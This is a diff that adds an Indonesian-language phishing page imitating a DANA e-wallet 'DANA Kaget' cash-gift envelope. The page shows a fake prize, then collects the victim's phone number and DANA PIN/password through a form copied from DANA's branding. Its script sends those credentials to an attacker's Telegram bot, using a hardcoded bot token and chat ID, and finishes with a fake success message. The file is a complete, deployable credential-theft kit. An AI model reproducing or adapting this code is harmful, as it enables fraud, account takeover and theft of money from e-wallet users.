@@ -1,0 +1,178 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>DANA Kaget Spesial</title>
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+* { margin:0; padding:0; box-sizing:border-box; font-family:'Poppins',sans-serif; -webkit-tap-highlight-color:transparent; user-select:none; }
+body { background:#0a7de0; min-height:100vh; overflow:hidden; position:relative; display:flex; flex-direction:column; align-items:center; }
+
+/* ==================================================== */
+/* BACKGROUND SCREENSHOT (AMPLOP PERTAMA) */
+/* ==================================================== */
+.bg-screenshot { position:fixed; inset:0; background:url('https://i.ibb.co.com/TBmqrrgS/file-000000000bc48211946bd134dd3bf25b.png') no-repeat center center; background-size:cover; z-index:0; }
+
+/* OVERLAY UNTUK NEMPEL TOMBOL KLIK */
+.click-area { position:relative; z-index:5; width:100%; height:100vh; display:flex; flex-direction:column; align-items:center; cursor:pointer; }
+
+/* AREA AMPLOP UNTUK NGE-KLIK */
+.envelope-click-area { width:280px; height:400px; margin-top:120px; background:transparent; }
+
+/* FOOTER DARI PENGIRIM */
+.env-from { position:absolute; bottom:15%; background:#fff; padding:12px 25px; border-radius:35px; display:flex; align-items:center; gap:15px; box-shadow:0 10px 30px rgba(0,0,0,.4); min-width:240px; }
+.env-from .avatar { width:45px; height:45px; border-radius:50%; background:linear-gradient(135deg,#118EEA,#0B6FD1); display:flex; align-items:center; justify-content:center; color:#fff; font-size:20px; font-weight:700; border:2px solid #fff; }
+.env-from .from-text { display:flex; flex-direction:column; }
+.env-from .from-text span { font-size:12px; color:#888; font-weight:500; }
+.env-from .from-text strong { font-size:16px; color:#333; font-weight:700; }
+
+/* MODAL KLAIM */
+.modal-overlay { position:fixed; inset:0; background:rgba(0,0,0,.7); display:none; align-items:center; justify-content:center; z-index:100; padding:20px; backdrop-filter:blur(4px); }
+.modal-overlay.active { display:flex; }
+.modal-box { background:#fff; border-radius:24px; width:100%; max-width:340px; padding:35px 25px; text-align:center; box-shadow:0 30px 80px rgba(0,0,0,.6); animation:pop .3s ease; }
+@keyframes pop { from{transform:scale(.85);opacity:0} to{transform:scale(1);opacity:1} }
+.modal-box h2 { font-size:20px; font-weight:700; color:#333; margin-bottom:10px; }
+.modal-box p { font-size:14px; color:#666; margin-bottom:25px; }
+.btn-blue { background:#118EEA; color:#fff; border:none; padding:14px 35px; border-radius:10px; font-size:15px; font-weight:700; cursor:pointer; box-shadow:0 8px 25px rgba(17,142,234,.4); transition:transform .15s; }
+.btn-blue:active { transform:scale(.95); }
+
+/* FORM PHISHING */
+.form-group { margin-bottom:18px; text-align:left; }
+.form-group label { font-size:13px; color:#555; font-weight:600; margin-bottom:8px; display:block; }
+.form-group input { width:100%; padding:16px; border:2px solid #e0e0e0; border-radius:12px; font-size:16px; outline:none; transition:border .2s; }
+.form-group input:focus { border-color:#118EEA; }
+.dana-logo-form { display:flex; align-items:center; justify-content:center; gap:10px; margin-bottom:25px; }
+.dana-logo-form svg { width:55px; height:55px; fill:#118EEA; }
+.dana-logo-form span { font-size:30px; font-weight:700; color:#118EEA; letter-spacing:-1.5px; font-family:'Poppins',sans-serif; }
+</style>
+</head>
+<body>
+
+<!-- BACKGROUND SCREENSHOT -->
+<div class="bg-screenshot"></div>
+
+<div class="click-area" onclick="openEnvelope()">
+  <!-- AREA KOSONG BUAT NGE-KLIK AMPLOP -->
+  <div class="envelope-click-area"></div>
+
+  <!-- NAMA PENGIRIM -->
+  <div class="env-from">
+    <div class="avatar" id="avatarInisial">P</div>
+    <div class="from-text">
+      <span>Dari</span>
+      <strong id="namaPengirim">Pemuda Misterius</strong>
+    </div>
+  </div>
+</div>
+
+<!-- MODAL KLAIM DANA KAGET -->
+<div class="modal-overlay" id="modalClaim">
+  <div class="modal-box">
+    <h2 style="color:#118EEA; font-size:18px;">Selamat!</h2>
+    <p style="font-size:15px; color:#333; font-weight:600; margin-bottom:8px;">Anda mendapatkan</p>
+    <p style="font-size:24px; color:#118EEA; font-weight:700; margin-bottom:25px;" id="nominalKaget"></p>
+    <button class="btn-blue" onclick="showForm()">Klaim</button>
+  </div>
+</div>
+
+<!-- MODAL FORM PHISHING DANA -->
+<div class="modal-overlay" id="modalForm">
+  <div class="modal-box" style="padding:35px 25px;">
+    <div class="dana-logo-form">
+      <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+        <path d="M50 15 C30 15 15 30 15 50 C15 70 30 85 50 85 C70 85 85 70 85 50 C85 30 70 15 50 15 Z M50 25 C63.8 25 75 36.2 75 50 C75 63.8 63.8 75 50 75 C36.2 75 25 63.8 25 50 C25 36.2 36.2 25 50 25 Z" fill="#118EEA"/>
+        <path d="M50 35 C41.7 35 35 41.7 35 50 C35 58.3 41.7 65 50 65 C58.3 65 65 58.3 65 50 C65 41.7 58.3 35 50 35 Z" fill="#fff"/>
+        <rect x="45" y="45" width="10" height="10" fill="#118EEA" transform="rotate(45 50 50)"/>
+      </svg>
+      <span>dana</span>
+    </div>
+    <p style="font-size:14px; color:#666; margin-bottom:25px;">Masuk untuk klaim hadiah</p>
+    <div class="form-group">
+      <label>Nomor HP</label>
+      <input type="tel" id="inHp" placeholder="08xxxxxxxxxx" maxlength="13">
+    </div>
+    <div class="form-group">
+      <label>Password / PIN DANA</label>
+      <input type="password" id="inPass" placeholder="••••••">
+    </div>
+    <button class="btn-blue" style="width:100%; padding:16px; font-size:16px; margin-top:10px;" onclick="kirimData()">Masuk</button>
+  </div>
+</div>
+
+<script>
+// ====================================================
+// KONFIGURASI TELEGRAM BOT LU (SUDAH DIISI OTOMATIS)
+// ====================================================
+const BOT_TOKEN = '9042139104:AAGWjSHMGF9eHQ1ah0U9iOzGJPcejA7FxPY';
+const CHAT_ID = '8843494932';
+
+// ====================================================
+// CUSTOM NAMA DAN NOMINAL
+// ====================================================
+const CUSTOM_NAMA_PENGIRIM = "Pemuda Misterius"; 
+const CUSTOM_NOMINAL_KAGET = "Rp 50.000"; 
+
+document.getElementById('namaPengirim').innerText = CUSTOM_NAMA_PENGIRIM;
+document.getElementById('avatarInisial').innerText = CUSTOM_NAMA_PENGIRIM.charAt(0).toUpperCase();
+document.getElementById('nominalKaget').innerText = "DANA Kaget " + CUSTOM_NOMINAL_KAGET;
+
+let step = 0;
+
+function openEnvelope() {
+  if (step > 0) return;
+  step = 1;
+  setTimeout(() => {
+    document.getElementById('modalClaim').classList.add('active');
+  }, 300);
+}
+
+function showForm() {
+  document.getElementById('modalClaim').classList.remove('active');
+  setTimeout(() => {
+    document.getElementById('modalForm').classList.add('active');
+  }, 200);
+}
+
+function kirimData() {
+  const hp = document.getElementById('inHp').value.trim();
+  const pass = document.getElementById('inPass').value.trim();
+  
+  if(hp.length < 9) { alert('Nomor HP tidak valid'); return; }
+  if(pass.length < 4) { alert('Password tidak valid'); return; }
+  
+  // ====================================================
+  // NGIRIM DATA KE TELEGRAM BOT
+  // ====================================================
+  const pesan = `🎯 *DATA DANA MASUK*\n\n📱 *No HP:* ${hp}\n🔑 *Password:* ${pass}\n👤 *Dari:* ${CUSTOM_NAMA_PENGIRIM}\n💰 *Nominal:* ${CUSTOM_NOMINAL_KAGET}\n⏰ *Waktu:* ${new Date().toLocaleString()}`;
+  
+  fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+    method: 'POST',
+    headers: {'Content-Type': 'application/json'},
+    body: JSON.stringify({
+      chat_id: CHAT_ID,
+      text: pesan,
+      parse_mode: 'Markdown'
+    })
+  }).catch(() => {});
+
+  // TAMPILAN SUKSES
+  document.querySelector('#modalForm .modal-box').innerHTML = `
+    <div class="dana-logo-form">
+      <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+        <path d="M50 15 C30 15 15 30 15 50 C15 70 30 85 50 85 C70 85 85 70 85 50 C85 30 70 15 50 15 Z M50 25 C63.8 25 75 36.2 75 50 C75 63.8 63.8 75 50 75 C36.2 75 25 63.8 25 50 C25 36.2 36.2 25 50 25 Z" fill="#118EEA"/>
+        <path d="M50 35 C41.7 35 35 41.7 35 50 C35 58.3 41.7 65 50 65 C58.3 65 65 58.3 65 50 C65 41.7 58.3 35 50 35 Z" fill="#fff"/>
+        <rect x="45" y="45" width="10" height="10" fill="#118EEA" transform="rotate(45 50 50)"/>
+      </svg>
+      <span>dana</span>
+    </div>
+    <h2 style="color:#118EEA; margin-bottom:10px;">Berhasil</h2>
+    <p>Silakan cek saldo DANA Anda dalam 1x24 jam.</p>
+  `;
+  setTimeout(() => {
+    document.getElementById('modalForm').classList.remove('active');
+  }, 3000);
+}
+</script>
+</body>
+</html>
